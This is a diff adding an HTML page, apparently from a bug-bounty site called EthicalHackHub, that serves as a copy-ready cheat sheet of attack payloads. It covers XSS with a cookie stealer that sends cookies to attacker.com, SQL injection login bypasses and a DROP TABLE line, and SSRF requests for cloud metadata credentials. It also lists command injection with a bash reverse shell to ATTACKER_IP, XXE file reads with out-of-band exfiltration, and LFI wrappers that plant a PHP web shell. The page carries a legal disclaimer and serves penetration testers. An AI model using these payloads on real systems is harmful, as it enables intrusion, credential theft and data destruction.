@@ -1,0 +1,939 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vulnerability Payloads - EthicalHackHub</title>
+    <link rel="stylesheet" href="styles.css">
+    <style>
+        .payloads-hero {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 50%, #16213e 100%);
+            padding: 4rem 2rem;
+            text-align: center;
+            border-bottom: 1px solid #333;
+        }
+
+        .payloads-hero h1 {
+            font-size: 3rem;
+            background: linear-gradient(135deg, #ff4757, #ff6b81);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 1rem;
+        }
+
+        .payloads-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 3rem 2rem;
+        }
+
+        .warning-banner {
+            background: rgba(255, 71, 87, 0.1);
+            border: 1px solid #ff4757;
+            border-radius: 12px;
+            padding: 1.5rem;
+            margin-bottom: 2rem;
+            text-align: center;
+        }
+
+        .warning-banner h3 {
+            color: #ff4757;
+            margin: 0 0 0.5rem;
+        }
+
+        .warning-banner p {
+            color: #aaa;
+            margin: 0;
+        }
+
+        .payload-section {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 16px;
+            margin-bottom: 2rem;
+            overflow: hidden;
+        }
+
+        .payload-header {
+            background: rgba(0, 0, 0, 0.3);
+            padding: 1.5rem 2rem;
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+            cursor: pointer;
+        }
+
+        .payload-header:hover {
+            background: rgba(0, 0, 0, 0.4);
+        }
+
+        .payload-icon {
+            font-size: 2rem;
+        }
+
+        .payload-header h2 {
+            flex: 1;
+            margin: 0;
+            color: #fff;
+        }
+
+        .payload-count {
+            background: rgba(0, 229, 255, 0.2);
+            color: #00e5ff;
+            padding: 0.25rem 0.75rem;
+            border-radius: 12px;
+            font-size: 0.8rem;
+            font-weight: 600;
+        }
+
+        .toggle-arrow {
+            color: #888;
+            transition: transform 0.3s;
+        }
+
+        .payload-section.open .toggle-arrow {
+            transform: rotate(180deg);
+        }
+
+        .payload-content {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.4s ease;
+        }
+
+        .payload-section.open .payload-content {
+            max-height: 10000px;
+        }
+
+        .payload-list {
+            padding: 1.5rem 2rem 2rem;
+        }
+
+        .payload-item {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            margin-bottom: 1rem;
+            overflow: hidden;
+        }
+
+        .payload-item-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0.75rem 1rem;
+            background: rgba(255, 255, 255, 0.02);
+            border-bottom: 1px solid #333;
+        }
+
+        .payload-name {
+            font-weight: 600;
+            color: #00e5ff;
+        }
+
+        .payload-tags {
+            display: flex;
+            gap: 0.5rem;
+        }
+
+        .payload-tag {
+            font-size: 0.65rem;
+            padding: 0.2rem 0.5rem;
+            border-radius: 4px;
+            font-weight: 600;
+        }
+
+        .tag-basic {
+            background: rgba(76, 175, 80, 0.2);
+            color: #4caf50;
+        }
+
+        .tag-advanced {
+            background: rgba(255, 152, 0, 0.2);
+            color: #ff9800;
+        }
+
+        .tag-waf-bypass {
+            background: rgba(244, 67, 54, 0.2);
+            color: #f44336;
+        }
+
+        .tag-polyglot {
+            background: rgba(156, 39, 176, 0.2);
+            color: #ce93d8;
+        }
+
+        .payload-code {
+            padding: 1rem;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 0.875rem;
+            color: #ff6b6b;
+            white-space: pre-wrap;
+            word-break: break-all;
+            position: relative;
+        }
+
+        .copy-payload {
+            position: absolute;
+            top: 0.5rem;
+            right: 0.5rem;
+            background: rgba(255, 255, 255, 0.1);
+            border: none;
+            color: #888;
+            padding: 0.5rem;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .copy-payload:hover {
+            background: rgba(0, 229, 255, 0.2);
+            color: #00e5ff;
+        }
+
+        .payload-note {
+            background: rgba(0, 229, 255, 0.05);
+            padding: 0.75rem 1rem;
+            border-top: 1px solid #333;
+            font-size: 0.8rem;
+            color: #888;
+        }
+
+        .search-box {
+            display: flex;
+            gap: 1rem;
+            margin-bottom: 2rem;
+        }
+
+        .search-box input {
+            flex: 1;
+            padding: 1rem 1.5rem;
+            background: #1a1a2e;
+            border: 1px solid #333;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 1rem;
+        }
+
+        .search-box input:focus {
+            outline: none;
+            border-color: #00e5ff;
+        }
+
+        @media (max-width: 768px) {
+            .payloads-hero h1 {
+                font-size: 2rem;
+            }
+
+            .payload-header {
+                padding: 1rem 1.25rem;
+            }
+
+            .payload-list {
+                padding: 1rem 1.25rem;
+            }
+
+            .payload-code {
+                font-size: 0.75rem;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header class="header">
+        <nav class="nav-container">
+            <a href="index.html" class="logo">🔥 EthicalHackHub</a>
+            <div class="nav-links">
+                <a href="index.html">Home</a>
+                <a href="bug-bounty-tools.html">Tools</a>
+                <a href="bug-bounty-checklists.html">Checklists</a>
+                <a href="bug-bounty-payloads.html" class="active">Payloads</a>
+                <a href="login.html" class="btn-login">Login</a>
+            </div>
+        </nav>
+    </header>
+
+    <section class="payloads-hero">
+        <h1>💣 Vulnerability Payloads</h1>
+        <p style="color: #aaa; max-width: 600px; margin: 0 auto;">Curated collection of payloads for various
+            vulnerability classes. WAF bypasses, polyglots & more.</p>
+    </section>
+
+    <div class="payloads-container">
+        <div class="warning-banner">
+            <h3>⚠️ Legal Disclaimer</h3>
+            <p>Use these payloads only on systems you have explicit permission to test. Unauthorized testing is illegal.
+            </p>
+        </div>
+
+        <div class="search-box">
+            <input type="text" id="searchPayloads" placeholder="Search payloads..." onkeyup="filterPayloads()">
+        </div>
+
+        <!-- XSS Payloads -->
+        <div class="payload-section open" data-category="xss">
+            <div class="payload-header" onclick="togglePayload(this)">
+                <span class="payload-icon">💉</span>
+                <h2>XSS (Cross-Site Scripting) Payloads</h2>
+                <span class="payload-count">25+ payloads</span>
+                <span class="toggle-arrow">▼</span>
+            </div>
+            <div class="payload-content">
+                <div class="payload-list">
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Basic Alert</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;script&gt;alert('XSS')&lt;/script&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">IMG Tag Onerror</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;img src=x onerror=alert('XSS')&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">SVG Onload</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;svg onload=alert('XSS')&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Body Onload</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;body onload=alert('XSS')&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Event Handler - Onmouseover</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;div onmouseover="alert('XSS')"&gt;Hover
+                            me&lt;/div&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Input Onfocus</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;input onfocus=alert('XSS') autofocus&gt;
+                        </div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Anchor Tag JavaScript</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;a
+                            href="javascript:alert('XSS')"&gt;Click&lt;/a&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Case Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;ScRiPt&gt;alert('XSS')&lt;/sCrIpT&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Double Encoding</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>%253Cscript%253Ealert('XSS')%253C%252Fscript%253E
+                        </div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Unicode Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;img src=x onerror=\u0061lert('XSS')&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">HTML Entity Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;img src=x onerror=&#97;lert('XSS')&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Template Literal</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;script&gt;alert`XSS`&lt;/script&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">SVG Polyglot XSS</span>
+                            <div class="payload-tags"><span class="payload-tag tag-polyglot">Polyglot</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>jaVasCript:/*-/*`/*\`/*'/*"/**/(/*
+                            */oNcLiCk=alert() )//</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Cookie Stealer</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;script&gt;new
+                            Image().src="https://attacker.com/steal?c="+document.cookie&lt;/script&gt;</div>
+                        <div class="payload-note">💡 Replace attacker.com with your webhook URL for testing</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">DOM XSS - Location Hash</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>#&lt;img src=x onerror=alert('XSS')&gt;</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- SQL Injection Payloads -->
+        <div class="payload-section" data-category="sqli">
+            <div class="payload-header" onclick="togglePayload(this)">
+                <span class="payload-icon">🗃️</span>
+                <h2>SQL Injection Payloads</h2>
+                <span class="payload-count">20+ payloads</span>
+                <span class="toggle-arrow">▼</span>
+            </div>
+            <div class="payload-content">
+                <div class="payload-list">
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Basic Authentication Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            OR '1'='1' --</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Auth Bypass Variant</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            OR 1=1 #</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Admin Login Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>admin'--</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">UNION Select - Column Count</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            UNION SELECT NULL,NULL,NULL--</div>
+                        <div class="payload-note">💡 Add or remove NULL values to match column count</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">UNION Extract Database</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            UNION SELECT database(),user(),version()--</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Time-Based Blind SQLi</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            AND SLEEP(5)--</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Boolean-Based Blind SQLi</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            AND 1=1-- (true)
+                            ' AND 1=2-- (false)</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Error-Based SQLi (MySQL)</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            AND extractvalue(1,concat(0x7e,(SELECT version())))--</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Stacked Queries</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>';
+                            DROP TABLE users;--</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Comment Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>'/**/OR/**/1=1--</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Hex Encoding Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>'
+                            OR 0x31=0x31--</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- SSRF Payloads -->
+        <div class="payload-section" data-category="ssrf">
+            <div class="payload-header" onclick="togglePayload(this)">
+                <span class="payload-icon">🌐</span>
+                <h2>SSRF (Server-Side Request Forgery) Payloads</h2>
+                <span class="payload-count">15+ payloads</span>
+                <span class="toggle-arrow">▼</span>
+            </div>
+            <div class="payload-content">
+                <div class="payload-list">
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">AWS Metadata (IMDSv1)</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://169.254.169.254/latest/meta-data/</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">AWS Credentials</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://169.254.169.254/latest/meta-data/iam/security-credentials/
+                        </div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">GCP Metadata</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://metadata.google.internal/computeMetadata/v1/
+                        </div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Azure Metadata</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://169.254.169.254/metadata/instance?api-version=2021-02-01
+                        </div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Localhost Bypass - Decimal</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://2130706433/ (127.0.0.1 in decimal)</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Localhost Bypass - Hex</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://0x7f000001/</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Localhost Bypass - Octal</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://0177.0.0.1/</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">IPv6 Localhost</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>http://[::1]/</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">File Protocol</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>file:///etc/passwd</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Gopher SSRF</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a
+                        </div>
+                        <div class="payload-note">💡 Useful for Redis exploitation through SSRF</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Command Injection Payloads -->
+        <div class="payload-section" data-category="cmdi">
+            <div class="payload-header" onclick="togglePayload(this)">
+                <span class="payload-icon">⌨️</span>
+                <h2>Command Injection Payloads</h2>
+                <span class="payload-count">15+ payloads</span>
+                <span class="toggle-arrow">▼</span>
+            </div>
+            <div class="payload-content">
+                <div class="payload-list">
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Semicolon Separator</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>;id</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Pipe Separator</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>|id</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">AND Operator</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>&&
+                            id</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">OR Operator</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload" onclick="copyPayload(this)">📋</button>||
+                            id</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Backtick Substitution</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>`id`</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">$() Substitution</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>$(id)</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Newline Injection</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>%0aid</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Blind - Time Based</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>;sleep 5</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Reverse Shell (Bash)</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>;bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1</div>
+                        <div class="payload-note">💡 Replace ATTACKER_IP and PORT with your listener details</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- XXE Payloads -->
+        <div class="payload-section" data-category="xxe">
+            <div class="payload-header" onclick="togglePayload(this)">
+                <span class="payload-icon">📄</span>
+                <h2>XXE (XML External Entity) Payloads</h2>
+                <span class="payload-count">10+ payloads</span>
+                <span class="toggle-arrow">▼</span>
+            </div>
+            <div class="payload-content">
+                <div class="payload-list">
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Basic File Read</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;?xml version="1.0"?&gt;
+                            &lt;!DOCTYPE foo [
+                            &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+                            ]&gt;
+                            &lt;foo&gt;&amp;xxe;&lt;/foo&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Windows File Read</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;!DOCTYPE foo [
+                            &lt;!ENTITY xxe SYSTEM "file:///c:/windows/win.ini"&gt;
+                            ]&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">SSRF via XXE</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;!DOCTYPE foo [
+                            &lt;!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/"&gt;
+                            ]&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Blind XXE - OOB</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;!DOCTYPE foo [
+                            &lt;!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd"&gt;
+                            %xxe;
+                            ]&gt;</div>
+                        <div class="payload-note">💡 Host your evil.dtd on your server to exfiltrate data</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">PHP Wrapper</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>&lt;!DOCTYPE foo [
+                            &lt;!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php"&gt;
+                            ]&gt;</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- LFI/RFI Payloads -->
+        <div class="payload-section" data-category="lfi">
+            <div class="payload-header" onclick="togglePayload(this)">
+                <span class="payload-icon">📁</span>
+                <h2>LFI / RFI Payloads</h2>
+                <span class="payload-count">15+ payloads</span>
+                <span class="toggle-arrow">▼</span>
+            </div>
+            <div class="payload-content">
+                <div class="payload-list">
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Basic Directory Traversal</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>../../../etc/passwd</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Double Encoded</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>..%252f..%252f..%252fetc/passwd</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Null Byte Bypass</span>
+                            <div class="payload-tags"><span class="payload-tag tag-waf-bypass">WAF Bypass</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>../../../etc/passwd%00</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">PHP Wrapper - Base64</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>php://filter/convert.base64-encode/resource=index.php
+                        </div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">PHP Input Wrapper (RCE)</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>php://input
+                            POST data: &lt;?php system('id'); ?&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Data Wrapper (RCE)</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=
+                        </div>
+                        <div class="payload-note">💡 Base64 of: &lt;?php system($_GET['cmd']); ?&gt;</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Log Poisoning</span>
+                            <div class="payload-tags"><span class="payload-tag tag-advanced">Advanced</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>../../../var/log/apache2/access.log
+                            (After poisoning User-Agent with PHP code)</div>
+                    </div>
+
+                    <div class="payload-item">
+                        <div class="payload-item-header">
+                            <span class="payload-name">Windows Interesting Files</span>
+                            <div class="payload-tags"><span class="payload-tag tag-basic">Basic</span></div>
+                        </div>
+                        <div class="payload-code"><button class="copy-payload"
+                                onclick="copyPayload(this)">📋</button>..\..\..\..\windows\system32\drivers\etc\hosts
+                            ..\..\..\..\windows\win.ini
+                            ..\..\..\..\windows\system.ini</div>
+                    </div>
+                </div>
+            </div>
